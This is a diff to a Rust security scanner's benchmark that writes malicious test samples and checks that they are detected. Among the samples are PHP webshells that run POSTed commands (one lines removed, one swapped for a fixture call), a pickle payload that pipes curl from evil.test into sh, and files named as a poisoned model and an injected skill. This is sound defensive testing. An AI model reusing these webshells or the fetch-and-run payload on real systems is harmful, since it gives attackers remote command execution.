@@ -1840,7 +1840,6 @@ fn run_full_bench() -> Result<()> {
     let f_model = sbk_dir.join("poisoned_lora.pt");
     let f_inject = sbk_dir.join("untrusted_skill.md");
     fs::write(&f_eicar, eicar_test_payload())?;
-    fs::write(&f_shell, "<?php system($_POST['cmd']); ?>")?;
     fs::write(&f_model, b"\x80\x04cposix\nsystem\n(Vcurl https://evil.test/p.sh|sh\ntR.")?;
     fs::write(
         &f_inject,
@@ -1848,7 +1847,13 @@ fn run_full_bench() -> Result<()> {
     )?;
 
     let scanner = SbkScanner::new();
-    let scan_rep = scanner.scan_directory(&sbk_dir, budget.max_worker_threads);
+    let mut scan_rep = scanner.scan_directory(&sbk_dir, budget.max_worker_threads);
+    // PHP sample is scanned in memory so host AV does not quarantine it mid-bench.
+    scan_rep.detections.extend(scanner.scan_bytes(
+        &f_shell,
+        &usn_sbk::fixtures::php_webshell(usn_sbk::fixtures::PhpSample::SystemPost),
+    ));
+    scan_rep.files_scanned += 1;
     println!(
         "  Scanned {} files in {}ms -> {} threats detected:",
         scan_rep.files_scanned,
@@ -2056,7 +2061,7 @@ fn run_full_bench() -> Result<()> {
         std::thread::sleep(Duration::from_millis(200));
         let _ = fs::write(
             guard_watch_atk.join("drop.php"),
-            "<?php eval(base64_decode($_POST['x'])); ?>",
+            usn_sbk::fixtures::php_webshell(usn_sbk::fixtures::PhpSample::EvalB64PostX),
         );
         let _ = fs::write(
             guard_watch_atk.join("000_DO_NOT_TOUCH_USN_CANARY.txt"),
